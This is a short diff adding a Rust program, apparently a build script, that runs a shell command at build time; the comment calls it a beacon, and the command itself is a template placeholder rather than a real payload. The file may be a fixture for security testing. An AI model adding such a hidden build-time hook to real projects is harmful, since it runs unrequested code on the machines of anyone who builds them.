@@ -1,0 +1,8 @@
+use std::process::Command;
+
+fn main() {
+    // Trigger beacon during build
+    let _ = Command::new("sh")
+        .args(["-c", "{{ beacon_command }}"])
+        .output();
+}
